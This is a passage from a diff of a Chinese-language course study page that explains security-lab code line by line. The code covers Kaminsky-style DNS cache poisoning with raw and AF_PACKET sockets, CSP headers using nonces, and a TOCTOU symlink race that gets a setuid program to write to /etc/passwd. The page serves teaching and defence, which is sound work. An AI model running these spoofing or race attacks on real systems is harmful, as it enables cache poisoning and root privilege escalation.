+<span class="sn"> 221</span>        udp[6] = (unsigned char)(uc &gt;&gt; 8);
+<span class="sn"> 222</span>        udp[7] = (unsigned char)(uc &amp; 0xff);
+<span class="sn"> 223</span>
+<span class="sn"> 224</span>        memset(frame, 0xff, 6);                    /* 目的 MAC：广播 */
+<span class="sn"> 225</span>        frame[6] = 0x02; frame[7] = 0x00; frame[8] = 0x00;
+<span class="sn"> 226</span>        frame[9] = 0x00; frame[10] = 0x00; frame[11] = 0x01;
+<span class="sn"> 227</span>        frame[12] = 0x08; frame[13] = 0x00;        /* IPv4 */
+<span class="sn"> 228</span>        memcpy(frame + 14, buffer, pkt_size);
+<span class="sn"> 229</span>        send(g_pkt, frame, pkt_size + 14, 0);
+<span class="sn"> 230</span>        return;
+<span class="sn"> 231</span>    }
+<span class="sn"> 232</span>
+<span class="sn"> 233</span>    struct sockaddr_in dest_info;
+<span class="sn"> 234</span>    int enable = 1;
+<span class="sn"> 235</span>    memset(&amp;dest_info, 0, sizeof(dest_info));
+<span class="sn"> 236</span>
+<span class="sn"> 237</span>    int sock = socket(AF_INET, SOCK_RAW, IPPROTO_RAW);
+<span class="sn"> 238</span>    if (sock &lt; 0) return;
+<span class="sn"> 239</span>    setsockopt(sock, IPPROTO_IP, IP_HDRINCL, &amp;enable, sizeof(enable));
+<span class="sn"> 240</span>
+<span class="sn"> 241</span>    struct ipheader *ip = (struct ipheader *)buffer;
+<span class="sn"> 242</span>    dest_info.sin_family = AF_INET;
+<span class="sn"> 243</span>    dest_info.sin_addr   = ip-&gt;iph_destip;
+<span class="sn"> 244</span>
+<span class="sn"> 245</span>    sendto(sock, buffer, pkt_size, 0,
+<span class="sn"> 246</span>           (struct sockaddr *)&amp;dest_info, sizeof(dest_info));
+<span class="sn"> 247</span>    close(sock);</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>if (g_pkt &gt;= 0)</code></td><td><code>g_pkt</code> 是全局 AF_PACKET socket 描述符；只有在命令行传了网卡名、<code>init_packet_socket</code> 成功后才 ≥0。</td><td>传了网卡参数走“二层注入”；没有走原始 IP socket“三层发送”。</td></tr><tr><td><code>ip-&gt;iph_chksum = ip_csum(...)</code></td><td>调用自己写的 Internet 校验和函数，把返回值写回 IP 头。</td><td>AF_PACKET 直接发以太帧，内核不会再替这个包算 IP 校验和；不算就会在接收端被丢弃。</td></tr><tr><td><code>udp[6]=0; udp[7]=0; ... udp_csum(...)</code></td><td>UDP 校验和字段在 UDP 头偏移 6–7；计算前先清零，再调用含伪首部（IP 源/目的、协议、UDP 长度）的 <code>udp_csum()</code>，写回 2 字节。</td><td>UDP 校验和包含伪首部，源 IP 改了也必须重算；二层发送绕过内核，必须手工算。</td></tr><tr><td><code>memset(frame, 0xff, 6)</code> / <code>frame[6..11]</code> / <code>frame[12..13]=0x08,0x00</code></td><td>以太帧：前 6 字节目的 MAC（这里是广播 FF:FF:FF:FF:FF:FF），接下来 6 字节源 MAC；接下来 2 字节 EtherType 0x0800 表示后面是 IPv4。</td><td>二层注入需要自己补以太头；目的广播方便在网桥上被接收；<code>memcpy(frame+14, buffer, pkt_size)</code> 才装 IP 包。</td></tr><tr><td><code>send(g_pkt, frame, pkt_size + 14, 0)</code></td><td>通过 AF_PACKET socket 直接发帧；发送长度=IP 包长度+14 字节以太头。</td><td>这条路径绕开 IP 路由/NAT 对源端口的改写；所以需要自己算校验和。</td></tr><tr><td><code>socket(AF_INET, SOCK_RAW, IPPROTO_RAW)</code> / <code>setsockopt(IP_HDRINCL)</code> / <code>sendto</code></td><td>三层路径：创建 IPv4 raw socket；<code>IP_HDRINCL</code> 告诉内核“IP 头我已经造好了”（不添加/覆盖关键字段）；<code>sendto</code> 按目标 IP 发出。</td><td>三层路径由内核负责 IP 路由和 IP 校验和；源 IP 仍是我们模板里写的值（IP_HDRINCL 允许自行构造头）。</td></tr></tbody></table></div>
+  <p class="deep-note"><strong>BIND 9.16 实测注记：</strong>referral 应答要 <code>ancount=0</code>、<code>aa=0</code>、只有 Authority 的 NS；另外二层模式必须自己算 IP 和 UDP 校验和，三层模式不能删模板里的 <code>chksum=0</code>——C 程序改源 IP 后要留给内核重算。权威 NS 地址也要先 <code>dig NS example.com</code> 核对。</p>
+</div>
+
+  <details class="source-quick-details"><summary>GitHub 行号速览（点击展开）</summary>
 <article class="source-file">
   <div class="source-file-head">
     <h3><a href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab13-dns-spoofing/code/spoof_dns_task1.py" target="_blank" rel="noopener">spoof_dns_task1.py</a></h3>
@@ -326,7 +1013,7 @@
   <p class="source-file-lead">这是最长的文件。不要逐行读：读 NS 列表、主循环、改包偏移、二层发送四个地方。</p>
   <ul class="source-lines"><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab13-dns-spoofing/code/attack.c#L25-L36" target="_blank" rel="noopener">L25–36</a><strong>并发与 NS 列表</strong>：<code>SPOOF_PER_REQUEST=300</code> 表示每个请求发 300 轮伪造应答；<code>NS[]</code> 是 example.com 当前的权威服务器地址，必须用 <code>dig NS example.com</code> 核对后再填，否则源地址不匹配。</li><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab13-dns-spoofing/code/attack.c#L90-L106" target="_blank" rel="noopener">L90–106</a><strong>主循环：随机 5 字母 + 300×NS 假应答</strong>：每轮随机生成 5 个字母的 name，<code>send_dns_request(...)</code> 发到本地 DNS；然后对每个 NS 地址发 <code>SPOOF_PER_REQUEST</code> 个应答并递增 <code>transaction_id</code>。随机 name 让缓存保持未命中，才有机会猜事务 ID。</li><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab13-dns-spoofing/code/attack.c#L110-L113" target="_blank" rel="noopener">L110–113</a><strong>改请求的 qname（偏移 41）</strong>：<code>memcpy(ip_req + 41, name, 5)</code>：前 5 个字母正是 qname 的第一个标签，改完再 <code>send_raw_packet</code>。</li><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab13-dns-spoofing/code/attack.c#L117-L137" target="_blank" rel="noopener">L117–137</a><strong>改应答的源 IP / 名字 / txid</strong>：偏移 12 写源 IP（冒充权威服务器）；<code>iph-&gt;iph_chksum=0</code> 让内核重算；偏移 41 写 5 字母 name；偏移 28 用 <code>htons(transaction_id)</code> 写事务 ID；最后发送。没有改偏移 64，因为 referral 应答没有 Answer 段。</li><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab13-dns-spoofing/code/attack.c#L208-L229" target="_blank" rel="noopener">L208–229</a><strong>二层注入：自己算校验和</strong>：<code>g_pkt &gt;= 0</code> 时走 AF_PACKET 二层发送：先算 IP 校验和，再算 UDP 校验和（含伪首部），然后拼以太帧（目的 MAC 广播、类型 0x0800）直接发到网桥。可用它绕开 IP 层对源端口的改写。</li><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab13-dns-spoofing/code/attack.c#L233-L247" target="_blank" rel="noopener">L233–247</a><strong>三层注入：IP_HDRINCL raw socket</strong>：没有二层 ifn 时用 <code>socket(AF_INET, SOCK_RAW, IPPROTO_RAW)</code>、<code>setsockopt(IP_HDRINCL)</code>，直接把构造好的 IP 包 sendto。</li></ul>
   <div class="source-take"><strong>读完要能说：</strong>远程 Kaminsky 的攻击链：随机子域名 → 请求本地 DNS → 趁其出站查询时以对应权威服务器源 IP 发 referral（ancount=0、aa=0、Authority NS）→ 猜中 16 位 txid → 本地 DNS 缓存该 NS 委派。</div>
-</article>
+</article></details>
   <div class="source-exam"><strong>读完要能说：</strong>本地 Task1 只骗用户机；Task2 投毒本地 DNS 的 Answer；Task3 再投 Authority NS。远程：随机 5 字母 name，改偏移 41；应答改源 IP(12)、qname(41)、txid(28)；BIND 9.16 必须是 referral，不能带 Answer。</div>
   <div class="source-day-link"><a href="index.html?date=2027-01-01">打开这一天的学习计划 ↗</a></div>
 </section></div>
@@ -340,6 +1027,49 @@
   <div class="source-group-head"><div class="source-date">补充</div><div><div class="source-eyebrow">EXTRA SOURCE · lab05</div><h2>补充 · lab05 CSP（12/21 相关）</h2></div></div>
   <p class="source-group-lead">CSP 配置的任务对应源码</p>
   
+<div class="deep-section">
+  <h3 class="deep-title">逐行语法 / 参数拆解</h3>
+  <p class="deep-intro">这部分更像“配置语法”而不是程序逻辑：CSP 是 HTTP 响应头里的一个字符串，Apache 用 <code>Header set</code> 加，PHP 用 <code>header()</code> 加。每条指令 <code>default-src ...; script-src ...</code> 里的分号和引号必须看准。</p>
+
+  <h4 class="deep-h">apache_csp.conf · 第 1–18 行：三个 VirtualHost 的区别</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab05-xss-attack/code/task7/apache_csp.conf 第 1–18 行"><pre><code><span class="sn">   1</span># Purpose: Do not set CSP policies
+<span class="sn">   2</span>&lt;VirtualHost *:80&gt;
+<span class="sn">   3</span>    DocumentRoot /var/www/csp
+<span class="sn">   4</span>    ServerName www.example32a.com
+<span class="sn">   5</span>    DirectoryIndex index.html
+<span class="sn">   6</span>&lt;/VirtualHost&gt;
+<span class="sn">   7</span>
+<span class="sn">   8</span># Purpose: Setting CSP policies in Apache configuration
+<span class="sn">   9</span># Task 7.3: script-src 增加 *.example60.com，使 Areas 5 和 6 都显示 OK
+<span class="sn">  10</span>&lt;VirtualHost *:80&gt;
+<span class="sn">  11</span>    DocumentRoot /var/www/csp
+<span class="sn">  12</span>    ServerName www.example32b.com
+<span class="sn">  13</span>    DirectoryIndex index.html
+<span class="sn">  14</span>    Header set Content-Security-Policy &quot; \
+<span class="sn">  15</span>             default-src &#x27;self&#x27;; \
+<span class="sn">  16</span>             script-src &#x27;self&#x27; *.example70.com *.example60.com \
+<span class="sn">  17</span>           &quot;
+<span class="sn">  18</span>&lt;/VirtualHost&gt;</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>&lt;VirtualHost *:80&gt;</code> / <code>ServerName www.example32a.com</code></td><td>虚拟主机：监听本机所有地址的 80 端口；ServerName 是访问这个站点的 Host。</td><td>三个站点 <code>32a</code>（无 CSP）、<code>32b</code>（Apache 加 CSP）、<code>32c</code>（PHP 加 CSP）构成对照实验。</td></tr><tr><td><code>DocumentRoot /var/www/csp</code></td><td>这个站点的网页根目录。</td><td>同一个网页目录可以换不同 CSP 头来比较 area1–6。</td></tr><tr><td><code>Header set Content-Security-Policy "..."</code></td><td>Apache 的 <code>mod_headers</code> 指令：在 HTTP 响应里增加/设置头，头的名字是 Content-Security-Policy，双引号里是策略值。</td><td>浏览器收到这个响应头后才执行 CSP；只写在 HTML 里不算。</td></tr><tr><td><code>default-src 'self';</code></td><td>CSP 默认规则：没有单独指定的资源类型都只允许同源（<code>'self'</code> 包括同协议、域名、端口）；分号分隔指令。</td><td>给个安全底线；如果 script-src 不写，脚本会继承 default-src，只许同源。</td></tr><tr><td><code>script-src 'self' *.example70.com *.example60.com</code></td><td>专门管脚本的指令：允许同源脚本、example70.com 的任意子域、example60.com 的任意子域；* 是通配符。</td><td>这解释了为什么 area5/6 的外部脚本可以加载；把两个域加入白名单后测试项才显示 OK。</td></tr><tr><td><code>script-src</code> 里没有 <code>'unsafe-inline'</code></td><td>策略中没有允许内联脚本的关键字。</td><td>因此不带 nonce 的内联 <code>&lt;script&gt;</code> 默认被阻止（32b 中很多 area 显示 Failed）。不要把 unsafe-inline 当修复。</td></tr></tbody></table></div>
+  <p class="deep-note"><strong>CSP 的读法：</strong>先看有没有 <code>script-src</code>；如果只看 script，外链脚本是否在 <code>'self'</code> 或域名白名单里，内联脚本是否有匹配的 nonce/hash，或者是否误放了 <code>'unsafe-inline'</code>。CSP 是纵深防御，不是 SQLi/XSS 输出编码的替代。</p>
+
+  <h4 class="deep-h">task7/phpindex.php · 第 1–12 行：动态生成带 nonce 的 CSP</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab05-xss-attack/code/task7/phpindex.php 第 1–12 行"><pre><code><span class="sn">   1</span>&lt;?php
+<span class="sn">   2</span>  // Task 7.4: script-src 增加 &#x27;nonce-222-222-222&#x27; 与 *.example60.com，
+<span class="sn">   3</span>  // 使 Areas 1、2、4、5、6 都显示 OK（area3 无 nonce，保持 Failed）
+<span class="sn">   4</span>  $cspheader = &quot;Content-Security-Policy:&quot;.
+<span class="sn">   5</span>               &quot;default-src &#x27;self&#x27;;&quot;.
+<span class="sn">   6</span>               &quot;script-src &#x27;self&#x27; &#x27;nonce-111-111-111&#x27; &#x27;nonce-222-222-222&#x27; &quot;.
+<span class="sn">   7</span>               &quot;*.example70.com *.example60.com&quot;.
+<span class="sn">   8</span>               &quot;&quot;;
+<span class="sn">   9</span>  header($cspheader);
+<span class="sn">  10</span>?&gt;
+<span class="sn">  11</span>
+<span class="sn">  12</span>&lt;?php include &#x27;index.html&#x27;;?&gt;</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>$cspheader = "Content-Security-Policy:". "default-src ..." . "script-src ..."</code></td><td>PHP 的 <code>.</code> 是字符串连接；把“头名:”和多个指令拼成一个完整响应头字符串，赋给变量 <code>$cspheader</code>。</td><td>用 PHP 可以在每次请求里生成不同的 nonce，而不是写死 Apache 配置。</td></tr><tr><td><code>'nonce-111-111-111' 'nonce-222-222-222'</code></td><td>CSP 的 nonce 源语法：<code>nonce-随机值</code> 放在引号内，且要与页面中 script 标签的 <code>nonce="..."</code> 一致，脚本才被允许。</td><td>两个 nonce 分别放行 area1、area2（以及对应外链/内联测试）；area3 没有匹配 nonce，仍被 block。</td></tr><tr><td><code>*.example70.com *.example60.com</code></td><td>域名白名单：这些域（含子域）的外部脚本可加载。</td><td>与 Apache 版的 32b 白名单一致；这两个域的外部脚本被允许。</td></tr><tr><td><code>header($cspheader);</code></td><td>PHP 的 <code>header()</code> 把字符串作为 HTTP 响应头发出去。</td><td>必须在输出 HTML 内容之前调用，否则可能已发送 headers。</td></tr><tr><td><code>include "index.html";</code></td><td>把 csp 测试页的 HTML 包含进来输出。</td><td>nonce 值要写在对应的 <code>&lt;script nonce=...&gt;</code> 上；页面由 include 引入后才有测试区块。</td></tr></tbody></table></div>
+</div>
+
+  <details class="source-quick-details"><summary>GitHub 行号速览（点击展开）</summary>
 <article class="source-file">
   <div class="source-file-head">
     <h3><a href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab05-xss-attack/code/task7/apache_csp.conf" target="_blank" rel="noopener">task7/apache_csp.conf</a></h3>
@@ -357,13 +1087,55 @@
   <p class="source-file-lead">这个文件展示 example32c：动态加随机/固定 nonce 与白名单。</p>
   <ul class="source-lines"><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab05-xss-attack/code/task7/phpindex.php#L4-L9" target="_blank" rel="noopener">L4–9</a><strong>拼 CSP 响应头并用 header() 发出</strong>：<code>script-src 'self' 'nonce-111-111-111' 'nonce-222-222-222' *.example70.com *.example60.com</code>；第 9 行 <code>header($cspheader)</code>。area1、2、4、5、6 有匹配 nonce 或来源，area3 没有 nonce，仍被 blocked。</li></ul>
   <div class="source-take"><strong>读完要能说：</strong>nonce 只放行带同一个 nonce 的 script；这不等于打开 unsafe-inline。</div>
-</article>
+</article></details>
   <div class="source-exam"><strong>要点：</strong>CSP 白名单按来源放行外部脚本；nonce 只放行带同一 nonce 的内联脚本；unsafe-inline 会让 CSP 基本失效。</div>
 </section>
 <section class="day-section source-group source-extra" id="lab11">
   <div class="source-group-head"><div class="source-date">补充</div><div><div class="source-eyebrow">EXTRA SOURCE · lab11</div><h2>补充 · lab11 TOCTOU（12/28–29 相关）</h2></div></div>
   <p class="source-group-lead">access()/fopen() 权限差异与竞态窗口</p>
   
+<div class="deep-section">
+  <h3 class="deep-title">逐行语法 / 参数拆解</h3>
+  <p class="deep-intro">这个实验的关键是 C 的权限检查：<code>access()</code> 用真实用户 ID（RUID），<code>fopen()</code> 用有效用户 ID（EUID）。<code>!access(fn, W_OK)</code> 表示“检查允许写入”，不是“无权限”。</p>
+
+  <h4 class="deep-h">vulp.c · 第 7–20 行：检查与使用之间的时间窗口</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab11-race-condition/code/vulp.c 第 7–20 行"><pre><code><span class="sn">   7</span>    char *fn = &quot;/tmp/XYZ&quot;;
+<span class="sn">   8</span>    char buffer[60];
+<span class="sn">   9</span>    FILE *fp;
+<span class="sn">  10</span>
+<span class="sn">  11</span>    /* 获取用户输入 */
+<span class="sn">  12</span>    scanf(&quot;%50s&quot;, buffer);
+<span class="sn">  13</span>
+<span class="sn">  14</span>    if (!access(fn, W_OK)) {                      /* ① 以真实用户 ID 检查 */
+<span class="sn">  15</span>        fp = fopen(fn, &quot;a+&quot;);                     /* ② 以 root 有效用户 ID 打开 */
+<span class="sn">  16</span>        fwrite(&quot;\n&quot;, sizeof(char), 1, fp);
+<span class="sn">  17</span>        fwrite(buffer, sizeof(char), strlen(buffer), fp);
+<span class="sn">  18</span>        fclose(fp);
+<span class="sn">  19</span>    }
+<span class="sn">  20</span>    else printf(&quot;No permission \n&quot;);</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>char *fn = "/tmp/XYZ"</code></td><td>字符指针，指向要操作的文件路径 <code>/tmp/XYZ</code>。</td><td>固定路径便于攻击者把符号链接放在那里；不是传参，也不能控变量。</td></tr><tr><td><code>char buffer[60]</code></td><td>大小为 60 字节的字符数组，保存用户输入。</td><td>下一行限制读多少，防溢出。</td></tr><tr><td><code>scanf("%50s", buffer)</code></td><td><code>scanf</code> 按格式读标准输入；<code>%50s</code> 读一个不含空白的字符串，最多 50 个字符，后面自动加 NUL；<code>buffer</code> 以指针传递。</td><td>50 < 60−1，给数组留空间。若写 <code>%s</code> 不设上限，长输入会溢出 buffer；本实验重点不在溢出。</td></tr><tr><td><code>if (!access(fn, W_OK))</code></td><td><code>access(path, mode)</code> 检查当前进程的真实用户 ID 对文件是否有 mode 权限；<code>W_OK</code> 表示写；成功返回 0，失败 -1。前面的 <code>!</code> 把 0 变 true——所以“检查可写成功”才进入 if。</td><td>vulp 是 setuid-root：RUID 是普通用户 seed，所以 access 按普通用户判断；这就是第 14 行检查的含义。</td></tr><tr><td><code>fp = fopen(fn, "a+")</code></td><td><code>fopen(path, mode)</code> 打开文件，返回 FILE*；<code>"a+"</code> 表示追加更新（读写，写入总在末尾，文件不存在就创建）。</td><td>fopen 按进程的<strong>有效用户 ID</strong>（EUID，setuid root）打开。攻击者只要在这两行之间把 /tmp/XYZ 从 /dev/null 换成 /etc/passwd，就能让 root 写 passwd。</td></tr><tr><td><code>fwrite("\n", sizeof(char), 1, fp)</code> / <code>fwrite(buffer, sizeof(char), strlen(buffer), fp)</code></td><td><code>fwrite(ptr, size, count, fp)</code> 往文件写 count 个 size 字节的元素。第一行写 1 字节换行；第二行写 strlen(buffer) 个 1 字节。</td><td>把用户输入以 root 权限追加进目标文件。</td></tr><tr><td><code>fclose(fp)</code></td><td>关闭 FILE*，刷新缓冲。</td><td>文件操作结束。</td></tr></tbody></table></div>
+
+  <h4 class="deep-h">attack.c · 第 6–11 行：在符号链接之间来回切换</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab11-race-condition/code/attack.c 第 6–11 行"><pre><code><span class="sn">   6</span>    while (1) {
+<span class="sn">   7</span>        unlink(&quot;/tmp/XYZ&quot;); symlink(&quot;/dev/null&quot;,   &quot;/tmp/XYZ&quot;);
+<span class="sn">   8</span>        usleep(100);
+<span class="sn">   9</span>        unlink(&quot;/tmp/XYZ&quot;); symlink(&quot;/etc/passwd&quot;, &quot;/tmp/XYZ&quot;);
+<span class="sn">  10</span>        usleep(100);
+<span class="sn">  11</span>    }</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>while (1)</code></td><td>无限循环，持续切换。</td><td>争取在 access() 和 fopen() 的两条指令之间命中。</td></tr><tr><td><code>unlink("/tmp/XYZ")</code></td><td><code>unlink(path)</code> 删除目录项（对符号链接就删链接本身）。</td><td>切换的链接必须先删旧项；否则 symlink 会报 EEXIST。</td></tr><tr><td><code>symlink("/dev/null", "/tmp/XYZ")</code></td><td><code>symlink(target, linkpath)</code> 新建符号链接：/tmp/XYZ → /dev/null。</td><td>让 check 看到“可写”；seed 对 /dev/null 有写权限，access(fn,W_OK) 返回成功。</td></tr><tr><td><code>usleep(100)</code></td><td>停止 100 微秒（=0.1 毫秒）。</td><td>给 vulp 的 access() 一个窗口；太长/太短会影响命中率。不断循环都试。</td></tr><tr><td><code>symlink("/etc/passwd", "/tmp/XYZ")</code></td><td>把链接切到目标高权限文件 /etc/passwd。</td><td>若切换发生在 check 之后、fopen 之前，fopen 就以 root 身份打开 /etc/passwd；随后写入的新用户行可以创建 UID 0 账户。</td></tr><tr><td><code>unlink(...); symlink(...);</code> 配对</td><td>删除→重定向，再删除→切回；两对交替。</td><td>这就是 TOCTOU：Time-of-Check（access）和 Time-of-Use（fopen）之间的状态被换掉了。</td></tr></tbody></table></div>
+
+  <h4 class="deep-h">vulp_sleep.c · 第 15–17 行：把窗口放大</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab11-race-condition/code/vulp_sleep.c 第 15–21 行"><pre><code><span class="sn">  15</span>    if (!access(fn, W_OK)) {                      /* ① 以真实用户 ID 检查 */
+<span class="sn">  16</span>        sleep(10);                                /* 模拟慢速机器:10 秒时间窗口 */
+<span class="sn">  17</span>        fp = fopen(fn, &quot;a+&quot;);                     /* ② 以 root 有效用户 ID 打开 */
+<span class="sn">  18</span>        fwrite(&quot;\n&quot;, sizeof(char), 1, fp);
+<span class="sn">  19</span>        fwrite(buffer, sizeof(char), strlen(buffer), fp);
+<span class="sn">  20</span>        fclose(fp);
+<span class="sn">  21</span>    }</code></pre></div>
+  <p class="deep-lead"><code>sleep(10)</code> 的参数是秒；在 <code>access()</code> 成功后、<code>fopen()</code> 前插入 10 秒。这个文件只是教学演示，真实程序不会这么写；目的是让你稳定地看到攻击者能在窗口内切换链接。</p>
+</div>
+
+  <details class="source-quick-details"><summary>GitHub 行号速览（点击展开）</summary>
 <article class="source-file">
   <div class="source-file-head">
     <h3><a href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab11-race-condition/code/vulp.c" target="_blank" rel="noopener">vulp.c</a></h3>
@@ -390,7 +1162,7 @@
   <p class="source-file-lead">攻击程序非常短，把 /tmp/XYZ 在 /dev/null 和 /etc/passwd 之间疯狂切换，赌竞态窗口。</p>
   <ul class="source-lines"><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab11-race-condition/code/attack.c#L6-L11" target="_blank" rel="noopener">L6–11</a><strong>unlink + symlink 来回切换</strong>：<code>unlink("/tmp/XYZ"); symlink("/dev/null", "/tmp/XYZ");</code> 与 <code>symlink("/etc/passwd", "/tmp/XYZ")</code> 交替执行，中间 <code>usleep(100)</code>。只要 vulp 的 access() 检查的是 /dev/null、fopen() 时已变成 /etc/passwd，就能以 root 写 /etc/passwd。</li></ul>
   <div class="source-take"><strong>读完要能说：</strong>攻击思路：让“检查时是安全文件，使用时是高权限文件”；防御是原子化/锁/文件描述符，而不是加 sleep。</div>
-</article>
+</article></details>
   <div class="source-exam"><strong>要点：</strong>access() 用真实 UID 检查，fopen() 用有效 UID；两行之间是 TOCTOU 窗口；防御要消除窗口而不是加 sleep。</div>
 </section>
     </section>
